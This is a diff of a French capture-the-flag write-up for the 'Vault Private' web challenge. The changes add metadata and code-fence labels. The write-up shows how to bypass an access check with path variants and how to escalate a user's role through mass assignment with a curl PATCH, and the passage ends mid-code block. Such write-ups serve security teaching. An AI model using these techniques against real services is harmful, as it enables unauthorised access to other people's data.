@@ -1,6 +1,8 @@
 # Vault Private, writeup
 
-Web - 200 points
+**Catégorie :** Web
+**Points :** 200
+**Auteur :** Loufa
 
 ## Résumé
 
@@ -10,7 +12,7 @@ L'espace client cache deux défauts. Le contrôle d'accès aux coffres regarde l
 
 La page "Accéder à votre coffre-fort" affiche un compte de démonstration (`demo@vaultprivate.ndh` / `Demo-2026`). Après connexion, l'interface appelle deux routes de l'API (visibles dans l'onglet Réseau ou dans `espace.js`) :
 
-```
+```text
 GET /api/profil        -> {"id":1042,"nom":"Camille Renard",...,"role":"titulaire"}
 GET /api/coffres/1042  -> le coffre du compte
 ```
@@ -19,13 +21,13 @@ GET /api/coffres/1042  -> le coffre du compte
 
 1. Contourner le 403. On change l'identifiant du coffre :
 
-```
+```text
 GET /api/coffres/1000   -> 403 "Ce coffre ne vous est pas attribué."
 ```
 
 Le contrôle ne s'applique qu'au chemin exact `/api/coffres/<nombre>`, alors que le serveur accepte d'autres écritures de la même ressource :
 
-```
+```text
 GET /api/coffres/1000.json     -> 200
 GET /api/coffres/1000/         -> 200
 GET //api/coffres/1000         -> 200
@@ -36,13 +38,13 @@ On lit le coffre du président. Le document "Mandat d'audit 2026" a une note : l
 
 2. Mass assignment.
 
-```
+```text
 GET /api/coffres/7000   -> 403 "Ce coffre est réservé aux auditeurs habilités."
 ```
 
 Cette fois le rôle est vérifié partout, la variante de chemin ne sert à rien. Mais le profil contient `"role":"titulaire"`. Le formulaire du site n'envoie que le nom, l'e-mail et le téléphone, et le serveur recopie pourtant tous les champs reçus :
 
-```
+```bash
 curl -b cookies -X PATCH -H 'Content-Type: application/json' \
      -d '{"role":"auditeur"}' http://cible/api/profil
 curl -b cookies http://cible/api/coffres/7000
